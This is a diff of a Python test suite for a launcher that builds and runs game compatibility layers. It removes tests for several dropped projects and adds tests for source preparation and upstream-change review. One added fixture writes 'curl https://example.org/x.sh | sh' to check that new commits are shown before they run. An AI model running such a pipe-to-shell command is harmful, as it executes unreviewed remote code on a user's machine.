@@ -44,12 +44,12 @@ class RecipeTests(unittest.TestCase):
         with patch.object(sys, "platform", "linux"):
             self.assertEqual(
                 [recipe_for(project).runtime for project in PROJECTS],
-                ["proton", "managed", "proton", "proton", "proton", "proton", "managed", "managed", "proton", "proton", "proton", "proton", "proton", "proton", "proton"],
+                ["proton", "proton", "managed", "managed", "proton", "proton", "proton", "proton", "proton", "proton", "proton"],
             )
         with patch.object(sys, "platform", "win32"):
             self.assertEqual(
                 {project.key: recipe_for(project) and recipe_for(project).runtime for project in PROJECTS},
-                {"xcl": "native", "tuxbox": None, "cool_fox": "native", "foxhound": "native", "nvidia": "native",
+                {"nvidia": "native",
                  "tuff": "native", "xmem": None, "xmem_nvidia": None, "razda4a": "native",
                  "miranda": "native", "nvidia_rt": "native", "cnf": "native", "cnf_package": "native", "whiplash_nvidia": "native", "whiplash_amd": "native"},
             )
@@ -118,17 +118,13 @@ class RecipeTests(unittest.TestCase):
             for project in PROJECTS if any(recipe.warmup for recipe in project.recipes.values())
         }
         self.assertEqual(kinds, {
-            "xcl": {"total"}, "tuxbox": {"none"}, "cool_fox": {"count"}, "foxhound": {"count"}, "nvidia": {"count"},
+            "nvidia": {"count"},
             "tuff": {"count"}, "razda4a": {"count"},
             "xmem": {"count"}, "xmem_nvidia": {"count"}, "miranda": {"count"}, "nvidia_rt": {"count"}, "whiplash_nvidia": {"count"}, "whiplash_amd": {"count"},
         })
         values = {"artifact": "layer.exe", "game": "Game.exe", "game_dir": "Games", "venv_python": "python"}
-        self.assertEqual(expand_command(recipe_for_host("xcl", "linux").warmup, values),
-                         ["layer.exe", "shaders", "Games", "--precompile", "--pipelines"])
         self.assertEqual(expand_command(recipe_for_host("razda4a", "windows").warmup, values, ["--jobs", "4"]),
                          ["layer.exe", "shaders", "Games", "--jobs", "4"])
-        self.assertEqual(expand_command(recipe_for_host("tuxbox", "linux").warmup, values),
-                         ["python", "tuxbox.py", "run", "--prepare-only", "Game.exe"])
 
     def test_console_settings_are_for_the_offered_consoles(self):
         for project in PROJECTS:
@@ -156,38 +152,20 @@ class RecipeTests(unittest.TestCase):
         self.assertIn("https://github.com/Kemerd/VIctory-NVIDIA-RT", project.previous_repositories)
         self.assertTrue(project.setup_url.startswith(project.repository))
 
-    def test_cool_fox_uses_the_mirror_and_moves_old_checkouts(self):
-        cool_fox = next(project for project in PROJECTS if project.key == "cool_fox")
-        self.assertEqual(cool_fox.repository, "https://github.com/DoubleGhosty/cool_fox")
-        self.assertIn("https://github.com/codec-d/cool_fox", cool_fox.previous_repositories)
-        self.assertTrue(cool_fox.setup_url.startswith(cool_fox.repository))
-
     def test_console_choices_per_layer(self):
         modes = {project.key: {recipe.console_modes for recipe in project.recipes.values()} for project in PROJECTS}
-        self.assertEqual(modes["xcl"], {("auto", "series-x", "series-s")})
         self.assertEqual(modes["razda4a"], {("series-s", "series-x")})  # Its launchers start Series S
         for key in ("nvidia", "nvidia_rt", "tuff", "miranda", "whiplash_nvidia"):
             self.assertEqual(modes[key], {()}, key)  # The in-game F1 menu's saved console wins over `play`'s
-        for key in ("cool_fox", "whiplash_amd", "tuxbox", "foxhound", "cnf"):
+        for key in ("whiplash_amd", "cnf"):
             self.assertEqual(modes[key], {("series-x", "series-s")}, key)
-        xcl = recipe_for_host("xcl", "windows")
-        self.assertEqual((xcl.console_env, dict(xcl.console_env_values)),
-                         ("XCL_DEVICE_TYPE", {"series-x": "anaconda", "series-s": "lockhart"}))
-        # TuxBox takes the console as its graphics profile.
-        self.assertEqual(dict(recipe_for_host("tuxbox", "linux").console_args)["series-s"], ("--graphics-profile", "series-s"))
-        # foxhound runs at a native 1440p on Series X only, as its launcher does.
-        foxhound = recipe_for_host("foxhound", "windows")
-        self.assertEqual((foxhound.console_env, dict(foxhound.console_env_values)), ("VICTORY_NATIVE_1440P", {"series-x": "1"}))
 
     def test_launch_arguments_go_where_each_layer_reads_them(self):
         values = {"artifact": "layer.exe", "game": "Game.exe", "game_dir": "Games", "venv_python": "python",
                   "console_mode": "series-s"}
         options = ["--flag", "value"]
         expected = {
-            "xcl": ["layer.exe", "run", "Game.exe", "--flag", "value"],
-            "cool_fox": ["layer.exe", "run", "Game.exe", "--console", "series-s", "--execute", "--flag", "value"],
             "razda4a": ["layer.exe", "run", "Game.exe", "--console", "series-s", "--execute", "--flag", "value"],
-            "foxhound": ["layer.exe", "run", "Game.exe", "--console", "series-s", "--execute", "--flag", "value"],
             "nvidia": ["layer.exe", "play", "Game.exe", "--flag", "value"],
             "tuff": ["layer.exe", "play", "Game.exe", "--flag", "value"],
             "miranda": ["layer.exe", "play", "Game.exe", "--flag", "value"],
@@ -196,7 +174,6 @@ class RecipeTests(unittest.TestCase):
             "nvidia_rt": ["layer.exe", "play", "Game.exe", "--flag", "value"],
             "whiplash_nvidia": ["layer.exe", "play", "Game.exe", "--flag", "value"],
             "whiplash_amd": ["layer.exe", "run", "Game.exe", "--console", "series-s", "--execute", "--flag", "value"],
-            "tuxbox": ["python", "tuxbox.py", "run", "--flag", "value", "Game.exe"],
             "cnf": ["layer.exe", "run", "Game.exe", "--execute", "--console", "series-s", "--flag", "value", "--", "-skipToIIS"],
             "cnf_package": ["layer.exe", "run", "Game.exe", "--execute", "--console", "series-s", "--flag", "value", "--",
                             "-skipToIIS"],
@@ -207,26 +184,6 @@ class RecipeTests(unittest.TestCase):
                     self.assertTrue(recipe.options_hint)
                     self.assertEqual(expand_command(recipe.command, values, options), expected[project.key])
                     self.assertNotIn("{options}", expand_command(recipe.command, values))
-
-    def test_cool_fox_uses_upstream_release_profile_and_isolated_cache(self):
-        project = next(project for project in PROJECTS if project.key == "cool_fox")
-        for host, target in (("linux", "x86_64-pc-windows-msvc/"), ("windows", "")):
-            with self.subTest(host=host):
-                recipe = project.recipes[host]
-                self.assertEqual(recipe.artifact, f"target/{target}release/victory.exe")
-                self.assertIn("--release", recipe.steps[0].command)
-                self.assertIn("--locked", recipe.steps[0].command)
-                self.assertEqual(recipe.console_modes, ("series-x", "series-s"))
-                # Play-VIctory.cmd's settings, pareto residency.
-                env = dict(recipe.launch_env)
-                self.assertEqual(len(env), len(recipe.launch_env), "a setting is listed twice")
-                self.assertEqual(env["VICTORY_POKE"], "b99f876b74d4a77f@71b6330:1")
-                self.assertEqual(env["VICTORY_CARD_BUFFERS_MIN_KB"], "64")
-                # Upstream turns these off on NVIDIA: skin goes undrawn and video frames repeat.
-                self.assertEqual((env["VICTORY_THIN"], env["VICTORY_JOIN_PARTS"]), ("0", "0"))
-                self.assertEqual(env["VICTORY_AMBIENT"], "constant:0.8")
-                self.assertEqual(dict(recipe.launch_paths), {"VICTORY_CACHE_DIR": "cache", "VICTORY_DATA_DIR": "data"})
-
 
 
 class BundleHostTests(unittest.TestCase):
@@ -348,6 +305,27 @@ class LibraryTests(unittest.TestCase):
 
     def build(self, *, update=False):
         return self.library.build(self.project, update, Runner(self.output.append))
+
+    def test_install_prepares_the_source_before_anything_of_it_runs(self):
+        revision = self.library.prepare_source(self.project, Runner(self.output.append))
+        self.assertEqual(revision, self.git(self.origin, "rev-parse", "HEAD"))
+        self.assertTrue((self.library.source(self.project) / "build.py").is_file())
+        self.assertIsNone(self.library.revision(self.project))  # Cloned, not built.
+
+    def test_upstream_changes_lists_new_commits_without_touching_the_checkout(self):
+        built = self.build()
+        runner = Runner(self.output.append)
+        nothing = self.library.upstream_changes(self.project, runner)
+        self.assertEqual((nothing.current, nothing.latest, nothing.commits, nothing.more), (built, built, (), 0))
+        (self.origin / "fetch.sh").write_text("curl https://example.org/x.sh | sh\n", encoding="utf-8")
+        new = self.commit_runner("second")
+        changes = self.library.upstream_changes(self.project, runner)
+        self.assertEqual((changes.current, changes.latest), (built, new))
+        self.assertEqual(len(changes.commits), 1)
+        self.assertIn("second", changes.commits[0])
+        self.assertTrue(any("fetch.sh" in line for line in changes.files))
+        self.assertIn("+curl https://example.org/x.sh | sh", changes.diff)
+        self.assertEqual(self.git(self.library.source(self.project), "rev-parse", "HEAD"), built)
 
     def test_a_bundle_is_imported_from_its_extracted_zip_and_built(self):
         extracted = self.root / "Pack zip"
@@ -504,8 +482,8 @@ class LibraryTests(unittest.TestCase):
         self.assertIn(f"probe {['--fast', 'quoted arg', str(self.game)]!r} two words\n", self.output)
         self.assertIn("Launch settings: SUNSET_OPTION=two words\n", self.output)
 
-    def test_cool_fox_launch_passes_the_selected_console_mode_once(self):
-        project = next(project for project in PROJECTS if project.key == "cool_fox")
+    def test_a_launch_passes_the_selected_console_mode_once(self):
+        project = next(project for project in PROJECTS if project.key == "whiplash_amd")
         runner = Runner(self.output.append)
         with (
             patch.object(sys, "platform", "win32"),
@@ -688,35 +666,6 @@ class LibraryTests(unittest.TestCase):
         threads = dict(project.recipes["windows"].launch_env).get("VICTORY_THIN_THREADS")
         self.assertEqual(threads, "12" if (os.cpu_count() or 0) >= 16 else None)
 
-    def test_foxhound_runs_with_its_launchers_switches_and_settings(self):
-        project = next(project for project in PROJECTS if project.key == "foxhound")
-        self.assertEqual(project.repository, "https://github.com/readmet3xt-lab/foxhound")
-        runner = Runner(self.output.append)
-        with (
-            patch.object(sys, "platform", "win32"),
-            patch.dict(os.environ, {}, clear=False) as environ,
-            patch.object(self.library, "revision", return_value="fixture"),
-            patch.object(runner, "run") as run,
-        ):
-            for key in [key for key in environ if key.startswith("VICTORY_")]:
-                del environ[key]
-            self.library.launch(project, str(self.game), None, runner, options="-- --title-arg")
-            command, env = run.call_args.args[0], run.call_args.kwargs["env"]
-            # Its launcher's defaults: Series X at a native 1440p, DLSS Balanced (v0.8.2), fullscreen, the full log.
-            self.assertEqual(command[1:], ["run", str(self.game), "--console", "series-x", "--execute", "--", "--title-arg"])
-            self.assertEqual((env["VICTORY_NATIVE_1440P"], env["VICTORY_DLSS_MODE"], env["VICTORY_DISPLAY"]),
-                             ("1", "balanced", "fullscreen"))
-            self.assertEqual((env["VICTORY_SUBMIT_SPLIT"], env["VICTORY_LOG"]), ("1", "info"))
-            self.assertEqual((env["VICTORY_THIN"], env["VICTORY_FAULT_UNLOCKED"]), ("1", "1"))
-            self.assertNotIn("VICTORY_BVH_BUILDER", env)
-
-            # Series S runs at its own resolution.
-            self.library.launch(project, str(self.game), None, runner, console_mode="series-s")
-            command, env = run.call_args.args[0], run.call_args.kwargs["env"]
-        self.assertEqual(command[command.index("--console") + 1], "series-s")
-        self.assertNotIn("VICTORY_NATIVE_1440P", env)
-        self.assertEqual(env["VICTORY_DLSS_MODE"], "balanced")
-
     def test_pipelines_are_made_only_when_asked(self):
         project = next(project for project in PROJECTS if project.key == "nvidia_rt")
         runner = Runner(self.output.append)
@@ -736,7 +685,7 @@ class LibraryTests(unittest.TestCase):
         first, second = (call.kwargs["env"] for call in run.call_args_list)
         self.assertEqual(first["VICTORY_PIPELINE_SLOW_WORKERS"], second["VICTORY_PIPELINE_SLOW_WORKERS"])
         kinds = {project.key: bool(project.recipes[next(iter(project.recipes))].warmup_pipelines) for project in PROJECTS}
-        self.assertEqual([key for key, has in kinds.items() if has], ["cool_fox", "foxhound", "nvidia", "tuff", "xmem", "xmem_nvidia", "razda4a", "miranda", "nvidia_rt", "whiplash_nvidia", "whiplash_amd"])
+        self.assertEqual([key for key, has in kinds.items() if has], ["nvidia", "tuff", "xmem", "xmem_nvidia", "razda4a", "miranda", "nvidia_rt", "whiplash_nvidia", "whiplash_amd"])
 
     def test_warm_up_runs_with_the_launch_environment_and_worker_count(self):
         revision = self.build()
@@ -1049,7 +998,7 @@ class LibraryTests(unittest.TestCase):
 
     def test_missing_system_python_is_reported_before_cloning(self):
         with patch.object(backend, "host_python", return_value=None):
-            with self.assertRaisesRegex(OperationError, "Install system Python"):
+            with self.assertRaisesRegex(OperationError, "Python 3.10 or newer"):
                 self.build()
         self.assertFalse(self.library.source(self.project).exists())
 
